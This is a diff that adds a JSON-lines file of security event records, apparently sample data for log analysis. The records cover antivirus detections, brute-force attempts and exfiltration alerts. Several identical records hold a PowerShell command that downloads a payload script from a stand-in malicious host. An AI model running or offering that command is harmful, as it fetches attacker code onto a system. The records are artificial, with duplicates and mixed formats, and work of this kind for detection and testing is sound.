@@ -1,0 +1,35 @@
+{"timestamp":"2026-05-05T12:10:00Z","ThreatName":"Win32/Exploit.CVE-2021-40444","ThreatType":"exploit","Action":"blocked","_severity":"high","source_ip":"185.220.101.1"}
+{"timestamp":"2026-05-05T12:11:00Z","ThreatName":"JS/TrojanDownloader.Agent","ThreatType":"trojan","Action":"cleaned","_severity":"medium","source_ip":"45.33.32.20"}
+{"timestamp":"2026-05-05T12:12:00Z","ThreatName":"Python/Backdoor","ThreatType":"backdoor","Action":"quarantined","_severity":"critical","source_ip":"103.45.67.89"}
+{"timestamp":"2026-05-05T12:12:00Z","ThreatName":"Python/Backdoor","ThreatType":"backdoor","Action":"quarantined","_severity":"critical","source_ip":"103.45.67.89"}
+{"timestamp":"2026-05-05T12:11:00Z","ThreatName":"JS/TrojanDownloader.Agent","ThreatType":"trojan","Action":"cleaned","_severity":"medium","source_ip":"45.33.32.20"}
+{"timestamp":"2026-05-05T12:11:00Z","ThreatName":"JS/TrojanDownloader.Agent","ThreatType":"trojan","Action":"cleaned","_severity":"medium","source_ip":"45.33.32.20"}
+{"timestamp":"2026-05-04T18:30:12","product":"ESET NOD32 Antivirus","event_type":"threat_detected","threat_name":"Win32/Agent.ABC","action":"blocked","file_path":"C:\\Users\\Public\\malware.exe","severity":"high"}
+{"timestamp":"2026-05-04T18:31:40","product":"ESET NOD32 Antivirus","event_type":"scan_completed","scan_type":"smart_scan","infected_files":2,"cleaned_files":2,"status":"completed","severity":"medium"}
+{"timestamp":"2026-05-04T18:33:22","product":"ESET NOD32 Antivirus","event_type":"ransomware_protection","threat_name":"Filecoder.CRYPTX","action":"blocked","target_path":"C:\\Users\\Maram\\Documents\\","severity":"critical"}
+{"timestamp":"2026-05-04T18:35:10","product":"ESET NOD32 Antivirus","event_type":"threat_detected","threat_name":"Win32/Agent.ABC","threat_type":"trojan","action":"blocked","file_path":"C:\\Users\\Public\\malware.exe","severity":"high"}
+{"timestamp":"2026-05-04T18:35:10","product":"ESET NOD32 Antivirus","event_type":"threat_detected","threat_name":"Win32/Agent.ABC","threat_type":"trojan","action":"blocked","file_path":"C:\\Users\\Public\\malware.exe","severity":"high"}
+{"timestamp":"2026-05-06T10:10:00","event_type":"brute_force","message":"Failed password for root from 192.168.1.55 port 22 ssh2","srcip":"192.168.1.55","attempts":15,"severity":"high"}
+{"timestamp":"2026-05-06T10:18:20","event_type":"suspicious_activity","process":"powershell.exe","command":"Invoke-WebRequest http://malicious.com/payload.ps1","src_ip":"192.168.1.88","severity":"medium"}
+{"timestamp":"2026-05-06T10:22:10","event_type":"data_exfiltration","message":"Large outbound traffic detected","source_ip":"192.168.1.150","bytes_sent":50000000,"destination":"8.8.8.8","severity":"high"}
+{"timestamp":"2026-05-06T10:18:20","event_type":"suspicious_activity","process":"powershell.exe","command":"Invoke-WebRequest http://malicious.com/payload.ps1","src_ip":"192.168.1.88","severity":"medium"}
+{"timestamp":"2026-05-06T10:18:20","event_type":"suspicious_activity","process":"powershell.exe","command":"Invoke-WebRequest http://malicious.com/payload.ps1","src_ip":"192.168.1.88","severity":"medium"}
+{"ThreatName":"Win32/Emotet.B","ThreatType":"Trojan","Action":"Quarantined","ScannerID":"pc-rh-01","_severity":"critical"}
+{"ThreatName":"Win32/Backdoor.AsyncRAT","ThreatType":"Backdoor","Action":"Quarantined","ScannerID":"pc-direction-01","_severity":"critical"}
+{"timestamp":"2026-05-04T18:20:00","message":"rootkit","severity":"high"}
+{"timestamp":"2026-05-04T18:20:00","message":"code injection","severity":"medium"}
+{"timestamp":"2026-05-04T18:20:00","message":"code injection","severity":"medium"}
+{"timestamp":"2026-05-04T18:20:00","message":"code injection","severity":"medium"}
+{"timestamp":"2026-05-04T18:20:00","message":"rootkit","severity":"high"}
+{"timestamp":"2026-05-04T18:20:00","message":"rootkit","severity":"high"}
+{"timestamp":"2026-05-04T18:20:00","message":"rootkit","severity":"high"}
+{"EventTime":"2026-05-08T10:03:44Z","ThreatName":"JS/TrojanDownloader.Agent","Severity":"high","ObjectName":"C:\\Users\\maram\\Downloads\\invoice.js","Action":"deleted","SourceIP":"185.220.101.33"}
+{"EventTime":"2026-05-08T15:11:44Z","ThreatName":"JS/TrojanDownloader.Agent","Severity":"high","ObjectName":"C:\\Users\\maram\\Downloads\\invoice.js","Action":"deleted","Scanner":"Real-time file system protection","Hostname":"DESKTOP-01"}
+{"EventTime":"2026-05-08T15:11:44Z","ThreatName":"JS/TrojanDownloader.Agent","Severity":"high","ObjectName":"C:\\Users\\maram\\Downloads\\invoice.js","Action":"deleted","Scanner":"Real-time file system protection","Hostname":"DESKTOP-01"}
+{"EventTime":"2026-05-08T15:11:44Z","ThreatName":"JS/TrojanDownloader.Agent","Severity":"high","ObjectName":"C:\\Users\\maram\\Downloads\\invoice.js","Action":"deleted","Scanner":"Real-time file system protection","Hostname":"DESKTOP-01"}
+{"EventTime":"2026-05-08T15:13:10Z","ThreatName":"Win64/HackTool.Mimikatz","Severity":"critical","ObjectName":"C:\\Tools\\mimikatz.exe","Action":"quarantined","Hostname":"SOC-PC","User":"MAR-PC\\\\maram"}
+{"EventTime":"2026-05-08T15:18:42Z","ThreatName":"Linux/CoinMiner","Severity":"high","ObjectName":"/tmp/xmrig","Action":"deleted","Hostname":"ubuntu-server","CPU_Usage":"98%","User":"root"}
+{"EventTime":"2026-05-08T15:18:42Z","ThreatName":"Linux/CoinMiner","Severity":"high","ObjectName":"/tmp/xmrig","Action":"deleted","Hostname":"ubuntu-server","CPU_Usage":"98%","User":"root"}
+{"EventTime":"2026-05-08T15:18:42Z","ThreatName":"Linux/CoinMiner","Severity":"high","ObjectName":"/tmp/xmrig","Action":"deleted","Hostname":"ubuntu-server","CPU_Usage":"98%","User":"root"}
+{"EventTime":"2026-05-08T15:18:42Z","ThreatName":"Linux/CoinMiner","Severity":"high","ObjectName":"/tmp/xmrig","Action":"deleted","Hostname":"ubuntu-server","CPU_Usage":"98%","User":"root"}
+{"EventTime":"2026-05-08T15:18:42Z","ThreatName":"Linux/CoinMiner","Severity":"high","ObjectName":"/tmp/xmrig","Action":"deleted","Hostname":"ubuntu-server","CPU_Usage":"98%","User":"root"}
